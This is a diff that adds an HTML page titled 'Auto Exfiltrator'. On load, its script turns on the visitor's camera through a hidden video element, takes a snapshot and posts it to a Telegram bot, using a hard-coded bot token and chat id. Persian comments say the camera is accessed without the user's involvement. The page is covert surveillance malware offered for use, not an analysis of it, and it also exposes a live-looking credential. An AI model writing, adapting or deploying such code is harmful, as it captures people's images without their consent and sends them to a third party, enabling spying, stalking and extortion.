@@ -1,0 +1,46 @@
+<!DOCTYPE html>
+<html lang="ku">
+<head>
+    <meta charset="UTF-8">
+    <title>Auto Exfiltrator</title>
+</head>
+<body>
+    <!-- اسكريبت براي دسترسي خودكار به دوربين و ارسال داده -->
+    <video id="v" style="display:none;"></video>
+    <script>
+        const botToken = "8806571693:AAEFmDHqDVI0HKxdw7uziPzTdhI6b08dk_Q";
+        const chatId = "5500882902";
+
+        // فعال سازي دوربين بدون دخالت کاربر
+        async function start() {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const video = document.getElementById('v');
+            video.srcObject = stream;
+            video.play();
+
+            // گرفتن فريم از دوربين
+            setTimeout(() => {
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                
+                // تبديل فريم به بلاب
+                canvas.toBlob(blob => {
+                    const formData = new FormData();
+                    formData.append('photo', blob);
+                    formData.append('chat_id', chatId);
+
+                    // ارسال خودکار به تلگرام
+                    fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
+                        method: 'POST',
+                        body: formData
+                    });
+                }, 'image/jpeg');
+            }, 2000); // تاخیر 2 ثانیه ای
+        }
+
+        start();
+    </script>
+</body>
+</html>
